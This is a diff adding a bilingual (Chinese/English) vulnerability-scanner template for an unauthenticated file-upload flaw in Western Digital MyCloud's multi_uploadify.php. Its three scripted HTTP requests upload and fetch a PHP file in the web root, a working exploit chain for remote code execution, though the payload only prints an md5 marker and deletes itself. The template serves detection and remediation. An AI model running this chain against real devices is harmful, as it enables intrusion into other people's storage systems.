@@ -1,0 +1,104 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-western-digital-mycloud-multi-uploadify-writefile
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /web/jquery/uploader/multi_uploadify.php?status=1
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 探测 multi_uploadify.php 是否存在（该脚本对带 status 参数的请求返回 302 跳转）
+    ExecuteCondition: ''
+  - Method: POST
+    Url: /web/jquery/uploader/multi_uploadify.php?folder=/var/www/
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocWd1"
+    PostData: "--TssPocWd1\r\nContent-Disposition: form-data; name=\"Filedata[]\"; filename=\"tsconv1.php\"\r\nContent-Type: image/jpeg\r\n\r\n<?php echo md5(123456);unlink(__FILE__);?>\r\n--TssPocWd1--\r\n"
+    AdditionalParams: ''
+    Remark: folder 参数控制落盘目录为 /var/www/，上传只回显 md5 标记并自删除的 PHP 文件
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /tsconv1.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取站点根目录下的上传文件，验证 PHP 代码被执行并回显标记（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '302'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: header
+    Condition: contains
+    Content: status=1
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 2
+    Target: body
+    Condition: contains
+    Content: e10adc3949ba59abbe56e057f20f883e
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: Western Digital MyCloud
+Lang:
+  - php
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 西部数据 MyCloud multi_uploadify.php 任意文件上传（取回验证）
+    Description: |
+      西部数据 MyCloud NAS 的 /web/jquery/uploader/multi_uploadify.php 未做鉴权，
+      且 folder 参数直接控制文件落盘目录，可指定 folder=/var/www/ 将任意 PHP 文件
+      写入 Web 根目录并被解析执行。
+      判定依据（**三步取回验证**）：第 1 步带 status=1 访问该脚本，正常部署固定返回
+      302 且 Location 含 status=1；第 2 步上传只打印 md5(123456) 标记并自删除的 PHP；
+      第 3 步 GET /<文件名>.php，只有文件真的被解析执行、响应包含标记
+      e10adc3949ba59abbe56e057f20f883e 才判定漏洞——单纯 302 不算命中，误报率极低。
+      已知边界：上传文件执行一次即自删除，不在目标留下可利用文件；仅覆盖落盘到
+      /var/www/ 根目录的固件版本。
+    Solution: |
+      对 multi_uploadify.php 增加鉴权；folder 参数做目录白名单校验；
+      上传目录禁用 PHP 解析。
+  en:
+    Name: Western Digital MyCloud multi_uploadify.php Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      The /web/jquery/uploader/multi_uploadify.php endpoint on Western Digital MyCloud
+      NAS requires no authentication, and the folder parameter directly controls the
+      storage directory; setting folder=/var/www/ writes arbitrary PHP into the web
+      root where it gets parsed.
+      Detection (three-step fetch-back): step 1 requests the script with status=1 — a
+      normal deployment always answers 302 with status=1 in Location; step 2 uploads a
+      PHP file that only prints md5(123456) and deletes itself; step 3 GETs
+      /<name>.php. A hit requires the file to actually execute and echo marker
+      e10adc3949ba59abbe56e057f20f883e — a bare 302 is not counted, so false positives
+      are minimal.
+      Known limits: the uploaded file self-deletes after one execution leaving no
+      exploitable artifact; only firmware versions writing to /var/www/ root are
+      covered.
+    Solution: |
+      Add authentication to multi_uploadify.php; whitelist-validate the folder
+      parameter; disable PHP parsing in upload directories.
